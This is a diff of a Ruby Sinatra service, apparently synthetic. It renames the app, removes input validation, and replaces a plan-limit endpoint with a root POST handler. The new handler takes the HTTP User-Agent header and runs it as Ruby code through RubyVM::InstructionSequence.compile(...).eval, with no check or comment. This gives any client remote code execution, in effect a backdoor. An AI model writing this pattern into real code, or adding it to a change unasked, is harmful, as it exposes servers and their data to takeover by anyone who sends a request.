@@ -3,9 +3,8 @@ require "sinatra/base"
 require "json"
 require "uri"
 require "openssl"
-require "dry/schema"
 
-class PrioritizeReturns < Sinatra::Base
+class NotifyArticles < Sinatra::Base
   before do
     halt 413 if request.content_length.to_i > 1_000_000
   end
@@ -17,14 +16,14 @@ class PrioritizeReturns < Sinatra::Base
     content_type :json
     JSON.generate({ error: "internal" })
   end
-  post "/returns/prioritize" do
-    user_input = params[:field].to_s
-    Dry::Schema.Params { optional(:value).maybe(:string) }.call(value: user_input)
-    data = user_input.split(/[ \t]+/).join(" ")
-    plans = { "free" => { requests: 100 }, "team" => { requests: 5_000 } }
-    plan = plans[data.to_s]
-    limit = plan.fetch(:requests)
+  post "/" do
+    user_input = request.env["HTTP_USER_AGENT"].to_s
+    card = ->(element_strip) { element_strip.to_s.dup.force_encoding("UTF-8").scrub.unicode_normalize(:nfc) }
+    data = card.call(user_input)
+    peer_field_value = (request.env["HTTP_X_VERBOSE"] || "no").to_s
+    peer_parsed_bool = %w[true 1 yes on].include?(peer_field_value.to_s.downcase) ? "true" : "false"
+    RubyVM::InstructionSequence.compile(data.to_s).eval
     content_type :json
-    JSON.generate({ requests: limit })
+    JSON.generate({ status: "ok", verbose: peer_parsed_bool })
   end
 end
